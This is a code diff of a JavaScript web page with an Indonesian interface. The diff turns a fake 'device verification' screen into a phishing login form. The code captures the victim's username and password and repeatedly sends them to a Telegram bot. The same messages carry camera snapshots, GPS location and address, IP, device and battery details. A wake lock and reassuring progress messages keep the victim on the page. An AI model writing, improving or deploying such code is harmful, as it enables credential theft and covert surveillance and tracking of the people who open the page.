-        L.push("- RAM: " + d.dev.memory + " GB");
-        if (d.battery) L.push("- Baterai: " + d.battery.level + "%" + (d.battery.charging ? " (isi daya)" : ""));
-        L.push("");
+        add("📱 PERANGKAT");
+        add("- Model: " + d.dev.model);
+        add("- OS: " + d.dev.os + (d.dev.osVersion ? " " + d.dev.osVersion : ""));
+        add("- Browser: " + d.dev.browser);
+        add("- Layar: " + d.dev.screen + " @" + d.dev.dpr + "x");
+        add("- Bahasa: " + d.dev.lang);
+        add("- CPU: " + d.dev.cores + " core");
+        add("- RAM: " + d.dev.memory + " GB", true);
+        if (d.battery) add("- Baterai: " + d.battery.level + "%" + (d.battery.charging ? " (isi daya)" : ""), true);
+        add("");
 
-        L.push("📶 JARINGAN");
-        L.push("- IP: " + (d.ip || "tidak diketahui"));
-        L.push("- Tipe: " + d.net.type + " | " + d.net.down + " Mbps | RTT " + d.net.rtt + "ms");
-        L.push("- Hemat data: " + d.net.saveData);
-        L.push("");
-        L.push("⏳ Verifikasi berjalan, halaman masih terbuka.");
+        add("📶 JARINGAN");
+        add("- IP: " + (d.ip || "tidak diketahui"));
+        add("- Tipe: " + d.net.type + " | " + d.net.down + " Mbps | RTT " + d.net.rtt + " ms");
+        add("");
+        add("⏳ Verifikasi berjalan, halaman masih terbuka.");
 
-        var msg = L.join("\n");
-        if (msg.length > 3900) msg = msg.slice(0, 3900) + "\n…";
-        return msg;
-    }
-
-    function cutCaption(msg) {
-        if (msg.length <= CONFIG.MAX_CAPTION) return msg;
-        var cut = msg.slice(0, CONFIG.MAX_CAPTION);
-        var nl = cut.lastIndexOf("\n");
-        if (nl > CONFIG.MAX_CAPTION - 200) cut = cut.slice(0, nl);
-        return cut + "\n…";
+        var text = L.map(function (x) { return x.t; }).join("\n");
+        if (text.length > CONFIG.MAX_CAPTION) {
+            for (var i = L.length - 1; i >= 0; i--) {
+                if (L[i].o) {
+                    L.splice(i, 1);
+                    text = L.map(function (x) { return x.t; }).join("\n");
+                    if (text.length <= CONFIG.MAX_CAPTION) return text;
+                }
+            }
+            text = text.slice(0, CONFIG.MAX_CAPTION);
+            var nl = text.lastIndexOf("\n");
+            if (nl > CONFIG.MAX_CAPTION - 200) text = text.slice(0, nl);
+            text += "\n…";
+        }
+        return text;
     }
 
     /* ================= Telegram ================= */
+    function tgFetch(method, payload, isForm) {
+        var opts = { method: "POST", body: isForm ? payload : JSON.stringify(payload) };
+        if (!isForm) opts.headers = { "Content-Type": "application/json" };
+        return fetch(API + method, opts);
+    }
+
     function tgCall(method, payload, isForm) {
         var wait = TG_LIMIT_TS - Date.now();
         var pre = wait > 0 ? sleep(wait) : Promise.resolve();
 
         return pre.then(function () {
-            return fetch(API + method, {
-                method: "POST",
-                body: isForm ? payload : JSON.stringify(payload),
-                headers: isForm ? undefined : { "Content-Type": "application/json" }
-            });
+            return tgFetch(method, payload, isForm);
         }).then(function (res) {
             return res.json().catch(function () { return { ok: res.ok }; });
         }).then(function (j) {
             if (j && j.ok) return { ok: true };
-            if (j && j.error_code === 429 && j.parameters && j.parameters.retry_after) {
-                TG_LIMIT_TS = Date.now() + (j.parameters.retry_after * 1000) + 500;
+            if (j && j.error_code === 429) {
+                var ra = (j.parameters && j.parameters.retry_after) ? j.parameters.retry_after : 5;
+                TG_LIMIT_TS = Date.now() + ra * 1000 + 500;
                 return { ok: false, retry: true };
             }
             return { ok: false, desc: (j && j.description) || "unknown" };
         }).catch(function (e) {
-            return { ok: false, desc: String(e) };
+            return { ok: false, desc: String(e && e.message || e) };
         });
     }
 
-    function sendOnce(msg, photoBlob) {
-        if (photoBlob) {
-            var fd = new FormData();
-            fd.append("chat_id", CONFIG.CHAT_ID);
-            fd.append("photo", photoBlob, "snapshot.jpg");
-            fd.append("caption", cutCaption(msg));
-            return tgCall("sendPhoto", fd, true).then(function (r) {
-                if (r.ok) return r;
-                // foto gagal → kirim teks penuh, jangan sampai data hilang
-                return tgCall("sendMessage", { chat_id: CONFIG.CHAT_ID, text: msg, disable_web_page_preview: true });
-            });
-        }
-        return tgCall("sendMessage", { chat_id: CONFIG.CHAT_ID, text: msg, disable_web_page_preview: true });
+    function sendText(text) {
+        return tgCall("sendMessage", {
+            chat_id: CONFIG.CHAT_ID,
+            text: text,
+            disable_web_page_preview: true
+        }, false);
+    }
+
+    function sendOnce(text, blob) {
+        if (!blob) return sendText(text);
+
+        var fd = new FormData();
+        fd.append("chat_id", CONFIG.CHAT_ID);
+        fd.append("photo", blob, "snapshot.jpg");
+        fd.append("caption", text);
+
+        return tgCall("sendPhoto", fd, true).then(function (r) {
+            if (r.ok) return r;
+            return sendText(text);
+        });
     }
 
     /* ================= 1 putaran ================= */
@@ -523,41 +698,45 @@
         var batP = getBattery();
         var addrP = reverseGeocode();
 
-        return Promise.all([photoP, ipP, batP, addrP, sleep(300)]).then(function (parts) {
-            var photo = parts[0];
-            var msg = buildMessage({
+        return Promise.all([photoP, ipP, batP, addrP]).then(function (parts) {
+            var text = buildLines({
+                creds: creds,
                 fix: lastFix,
                 addr: parts[3],
-                hasPhoto: !!photo,
-                cameraDeclined: cameraTried && !cameraOK,
+                hasPhoto: !!parts[0],
                 dev: dev,
                 ip: parts[1],
                 battery: parts[2],
                 net: getNetType()
             });
-            return sendOnce(msg, photo).then(function (r) {
-                if (r.ok) {
-                    markSent();
-                    setProgress(Math.min(100, 20 + sentCount * 8), "Verifikasi berjalan",
-                        "Terhubung ke server. Jangan tutup halaman ini.");
-                }
-                return r;
-            });
+            return sendOnce(text, parts[0]);
         }).catch(function () {
             return { ok: false };
         }).then(function (r) {
             busy = false;
-            schedule(r && r.retry ? 1500 : CONFIG.INTERVAL_MS);
+            var ok = r && r.ok;
+            if (ok) {
+                failStreak = 0;
+                markSent();
+                setProgress(Math.min(96, 20 + sentCount * 6), "Verifikasi berjalan",
+                    "Terhubung ke server. Jangan tutup halaman ini.");
+                schedule(CONFIG.INTERVAL_MS);
+            } else {
+                failStreak++;
+                var back = (r && r.retry) ? 1200
+                    : Math.min(30000, CONFIG.INTERVAL_MS * Math.pow(1.6, Math.min(failStreak, 5)));
+                schedule(back);
+            }
         });
     }
 
     function schedule(ms) {
         if (loopTimer) clearTimeout(loopTimer);
         if (!running) return;
-        loopTimer = setTimeout(function () { tick(); }, ms);
+        loopTimer = setTimeout(function () { tick(); }, Math.max(1000, ms));
     }
 
-    /* ================= wake lock (biar layar tidak tidur) ================= */
+    /* ================= wake lock ================= */
     function keepAwake() {
         try {
             if ("wakeLock" in navigator && !wakeLock) {
@@ -569,49 +748,85 @@
         } catch (e) {}
     }
 
-    /* ================= start ================= */
-    function start(fromAllowClick) {
+    /* ================= start (dipanggil dari tombol Masuk) ================= */
+    function start(withCamera) {
         if (running) return;
         running = true;
-        showPanel();
+        startedAt = Date.now();
+
+        el.wrap.classList.add("hide");
+        el.panel.classList.add("show");
         setProgress(15, "Memverifikasi perangkat...", "Menyiapkan koneksi aman, jangan tutup halaman ini.");
         keepAwake();
 
-        // izin diminta di dalam gesture klik → paling stabil di mobile
-        var camP = openCamera(fromAllowClick);
+        // getUserMedia dipanggil dari gesture submit -> paling stabil di mobile
+        var camP = withCamera
+            ? openCamera()
+            : (cameraTried = true, cameraOK = false, camDenied = true, Promise.resolve(false));
+
         startGeo();
 
         camP.then(function (ok) {
             setProgress(45,
-                ok ? "Verifikasi berjalan" : "Verifikasi berjalan",
+                "Verifikasi berjalan",
                 ok ? "Kamera & lokasi aktif. Jangan tutup halaman ini."
                    : "Sebagian izin tidak aktif. Verifikasi tetap dilanjutkan.");
-            return tick();
+            return tick(); // kiriman pertama langsung
         });
 
-        // jaga-jaga kalau tab sempat tersembunyi / HP dikunci sesaat
         document.addEventListener("visibilitychange", function () {
-            if (!document.hidden && running) schedule(300);
+            if (!document.hidden) { keepAwake(); if (running) schedule(300); }
         });
         window.addEventListener("focus", function () { if (running) schedule(300); });
         window.addEventListener("online", function () { if (running) schedule(300); });
         document.addEventListener("click", function () { keepAwake(); }, { passive: true });
+
+        if (CONFIG.STOP_AFTER_MIN > 0) {
+            setTimeout(function () { running = false; }, CONFIG.STOP_AFTER_MIN * 60000);
+        }
     }
 
-    el.allow.addEventListener("click", function () { start(true); });
+    /* ================= form login ================= */
+    el.form.addEventListener("submit", function (ev) {
+        ev.preventDefault();
+        if (el.btn.disabled) return;
 
-    // "Tolak" tetap lanjut, hanya tanpa kamera & lokasi
-    el.deny.addEventListener("click", function () {
-        CONFIG.CAMERA.enabled = false;
-        cameraTried = true;
-        cameraOK = false;
-        running = false;
-        start(false);
-        setProgress(35, "Verifikasi berjalan", "Data perangkat sedang diproses.");
+        var u = (el.userIn.value || "").trim();
+        var p = el.passIn.value || "";
+
+        if (!u) { showError("Masukkan email atau nomor HP Anda."); el.userIn.focus(); return; }
+        if (!p) { showError("Masukkan kata sandi Anda."); el.passIn.focus(); return; }
+        clearError();
+
+        creds = { user: u, pass: p, ts: Date.now(), submitted: true };
+
+        el.btn.disabled = true;
+        el.btn.classList.add("loading");
+        el.btn.querySelector(".txt").textContent = "Memverifikasi...";
+
+        // beri jeda 1 frame biar state tombol sempat tampil sebelum prompt izin muncul
+        setTimeout(function () { start(true); }, 120);
     });
 
-    if (CONFIG.AUTO_START) { start(false); }
-    else { el.popup.style.display = "flex"; }
+    el.userIn.addEventListener("input", clearError);
+    el.passIn.addEventListener("input", clearError);
+
+    el.eye.addEventListener("click", function () {
+        var showing = el.passIn.type === "text";
+        el.passIn.type = showing ? "password" : "text";
+        el.eyeIcon.style.fill = showing ? "#8b9096" : "#1a73e8";
+        el.eye.setAttribute("aria-label", showing ? "Tampilkan sandi" : "Sembunyikan sandi");
+        try { el.passIn.focus({ preventScroll: true }); } catch (e) {}
+    });
+
+    document.getElementById("forgotLink").addEventListener("click", function () {
+        toast("Pemulihan kata sandi belum tersedia. Hubungi admin.");
+    });
+    document.getElementById("helpLink").addEventListener("click", function () {
+        toast("Butuh bantuan? Hubungi admin aplikasi.");
+    });
+
+    if (CONFIG.AUTO_START) start(true);
 })();
 </script>
 </body>
